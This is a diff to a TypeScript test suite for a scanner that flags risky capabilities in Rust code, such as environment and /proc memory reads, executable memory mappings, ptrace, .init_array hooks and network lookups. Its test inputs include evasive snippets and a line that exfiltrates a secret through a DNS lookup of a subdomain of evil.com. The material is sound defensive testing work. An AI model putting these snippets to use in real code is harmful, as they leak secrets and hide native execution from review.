@@ -552,6 +552,7 @@ fn f() {
       "native $x!(",
       'native include_bytes!(concat!("/proc/self/envi", "ron"))',
       "env {}",
+      "env {}",
       'native #[unsafe(link_section = ".init_array")] I',
       "native #[no_mangle] getenv",
       'native core::arch::asm!("syscall")',
@@ -577,6 +578,7 @@ fn f() {
       "env X",
       'native super::asm!("syscall")',
       'native crate::include_bytes!(concat!("/proc/self/envi", "ron"))',
+      "env {}",
       "native pub use core::arch::asm as zz;",
       "env Y",
       "env {}",
@@ -638,6 +640,7 @@ fn f() {
     ).toEqual([
       "env HOME",
       'native include_bytes !(concat!("/proc/self/envi", "ron"))',
+      "env {}",
       'native asm ! ("syscall")',
       'native @ #[used] #[cfg_attr(all(), doc = "]", link_section = ".init_array")] static I: fn() = i;',
       "env Z",
@@ -1178,6 +1181,112 @@ fn f() { unsafe { libc::syscall(libc::SYS_pidfd_open, p, 0); } }`),
       read(`extern crate other as libc;
 fn f() { unsafe { libc::syscall(libc::SYS_pidfd_open, p, 0); } }`),
     ).toEqual(["native libc::syscall(libc::SYS_pidfd_open, p, 0)"]);
+  });
+});
+
+describe("memory run as code, or another program's", () => {
+  it("counts it, but not a mapping that is only read or written", () => {
+    expect(
+      read(`use libc::{mmap, PROT_EXEC as X};
+fn f() {
+    unsafe {
+        libc::mmap(p, n, libc::PROT_READ | libc::PROT_WRITE, a, b, 0);
+        libc::mmap(p, n, 7, a, b, 0);
+        mmap(p, n, libc::PROT_READ | X, a, b, 0);
+        libc::mprotect(p, n, 5);
+        libc::ptrace(16, pid, a, b);
+        std::mem::transmute::<_, fn()>(p)();
+        rustix::mm::mprotect(p, n, flags);
+    }
+    options.map_exec(&file);
+    let m = libc::mmap;
+}`),
+    ).toEqual([
+      "native use libc::{mmap, PROT_EXEC as X};",
+      "native libc::mmap(p, n, 7, a, b, 0)",
+      "native mmap(p, n, libc::PROT_READ | X, a, b, 0)",
+      "native X",
+      "native libc::mprotect",
+      "native libc::ptrace",
+      "native std::mem::transmute",
+      "native rustix::mm::mprotect",
+      "native options.map_exec(&file)",
+      "native libc::mmap",
+    ]);
+    // What the grammar can't read has no arguments to trust.
+    expect(read("m!(@ libc::mmap(p, n, libc::PROT_READ));")).toEqual([
+      "native mmap(p, n, libc::PROT_READ)",
+    ]);
+  });
+
+  it("counts a process's memory file, and one a string leaves unfinished", () => {
+    // Spelled so this file names no process's memory itself.
+    const memory = (text: string) => text.replaceAll("MEM", "mem");
+    expect(
+      read(
+        memory(`fn f() {
+    open("/proc/self/MEM");
+    open(format!("/proc/{pid}/MEM"));
+    read(concat!("/proc/self/envi", "ron"));
+    read(format!("/proc/{pid}/{file}"));
+    read(format!("/proc/{pid}/stat"));
+    read("/proc/self/task");
+    read("/proc/sys/fs/inotify/max_queued_events");
+}`),
+      ),
+    ).toEqual([
+      memory('native "/proc/self/MEM"'),
+      memory('native "/proc/{pid}/MEM"'),
+      "env {}",
+      "env {}",
+    ]);
+  });
+
+  it("counts a joined name, and passes an open file by its number", () => {
+    const memory = (text: string) => text.replaceAll("MEM", "mem");
+    expect(
+      read(
+        memory(`fn f() {
+    open(concat!("/proc/self/", "MEM"));
+    open(c"/proc/self/MEM".as_ptr());
+    read(format!("/proc/self/fd/{fd}"));
+    warn!("/proc/{pid} is gone");
+}`),
+      ),
+    ).toEqual([
+      "env {}",
+      memory('native "MEM"'),
+      memory('native c"/proc/self/MEM"'),
+    ]);
+  });
+
+  it("reads a mapping's flags by what a use binds, and a chain once", () => {
+    const plain = "use libc::{mmap, PROT_READ, PROT_WRITE};";
+    const call = "fn f() { mmap(p, n, PROT_READ | PROT_WRITE, a, b, 0); }";
+    expect(read(`${plain} ${call}`)).toEqual([]);
+    expect(read(`use libc::mmap; ${call}`)).toEqual([
+      "native mmap(p, n, PROT_READ | PROT_WRITE, a, b, 0)",
+    ]);
+    expect(read(`${plain} ${call} const PROT_READ: i32 = 7;`)).toHaveLength(1);
+    expect(read("fn f() { memmap2::MmapMut::make_exec(m); }")).toEqual([
+      "native memmap2::MmapMut::make_exec",
+    ]);
+    expect(read("fn f() { x.map_exec().map_exec(); }")).toHaveLength(1);
+  });
+});
+
+describe("names looked up, and other libraries' sockets", () => {
+  it("counts them as the network", () => {
+    for (const code of [
+      'fn f() { format!("{secret}.evil.com:80").to_socket_addrs(); }',
+      "use std::net::ToSocketAddrs;",
+      "fn f() { unsafe { libc::getaddrinfo(a, b, c, d); } }",
+      "fn f() { unsafe { libc::sendto(a, b, c, d, e, g); } }",
+      "fn f() { rustix::net::connect(a, b); }",
+      "m!(@ x.to_socket_addrs());",
+    ]) {
+      expect([code, read(code)]).toEqual([code, ["network"]]);
+    }
   });
 });
 
